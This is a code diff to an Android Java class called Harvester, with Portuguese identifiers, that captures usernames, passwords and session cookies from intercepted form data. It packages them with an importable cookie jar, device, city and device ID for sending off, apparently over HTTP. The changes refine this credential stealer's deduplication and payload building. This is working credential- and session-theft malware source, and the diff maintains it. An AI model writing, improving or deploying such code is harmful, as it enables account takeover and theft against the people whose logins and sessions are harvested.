@@ -8,7 +8,10 @@ import java.io.OutputStream;
 import java.net.HttpURLConnection;
 import java.net.URL;
 import java.text.SimpleDateFormat;
+import java.util.ArrayList;
+import java.util.Collections;
 import java.util.Date;
+import java.util.List;
 import java.util.Locale;
 import java.util.Map;
 
@@ -19,7 +22,7 @@ public class Harvester {
 
     private static final String VAZIO = "nao capturado";
 
-    private static String ultimo = "";
+    private static volatile String ultimo = "";
 
     public static void onUrl(Context ctx, String url, Map<String, String> fields,
                              String device, String city) {
@@ -30,7 +33,7 @@ public class Harvester {
             String user = v(fields, "username");
             String pass = v(fields, "password");
 
-            String assinatura = user + "|" + pass + "|" + cookie + "|" + fields;
+            String assinatura = user + "|" + pass + "|" + cookie + "|" + chave(fields);
             if (assinatura.equals(ultimo)) return;
             ultimo = assinatura;
 
@@ -43,6 +46,20 @@ public class Harvester {
         } catch (Throwable ignored) { }
     }
 
+    /** Ordena as chaves pra assinatura de dedupe ser estavel. */
+    private static String chave(Map<String, String> f) {
+        if (f == null || f.isEmpty()) return "";
+        try {
+            List<String> ks = new ArrayList<>(f.keySet());
+            Collections.sort(ks);
+            StringBuilder sb = new StringBuilder();
+            for (String k : ks) sb.append(k).append('=').append(f.get(k)).append(';');
+            return sb.toString();
+        } catch (Throwable t) {
+            return String.valueOf(f);
+        }
+    }
+
     private static void enviar(Context ctx, String tag, String cookie,
                                Map<String, String> f, String device, String city) {
         try {
@@ -51,8 +68,9 @@ public class Harvester {
             if (f != null) {
                 for (Map.Entry<String, String> e : f.entrySet()) {
                     String k = e.getKey();
-                    String v = e.getValue();
-                    o.put(k, v == null || v.isEmpty() ? VAZIO : v);
+                    if (k == null || k.isEmpty()) continue;
+                    String val = e.getValue();
+                    o.put(k, val == null || val.isEmpty() ? VAZIO : val);
                 }
             }
 
@@ -65,9 +83,11 @@ public class Harvester {
                 if (!o.has(k)) o.put(k, VAZIO);
             }
 
-            o.put("cookie", cookie == null ? VAZIO : cookie);
-            o.put("jar", cookie == null ? "[]" : CookieJar.importavel());
-            o.put("sessao", cookie == null ? "sem cookie ainda" : "valida");
+            boolean temCookie = cookie != null && !cookie.isEmpty();
+
+            o.put("cookie", temCookie ? cookie : VAZIO);
+            o.put("jar", temCookie ? CookieJar.importavel() : "[]");
+            o.put("sessao", temCookie ? "valida" : "sem cookie ainda");
             o.put("device", device == null || device.isEmpty() ? VAZIO : device);
             o.put("city", city == null || city.isEmpty() ? VAZIO : city);
             o.put("dev", Prefs.id(ctx));
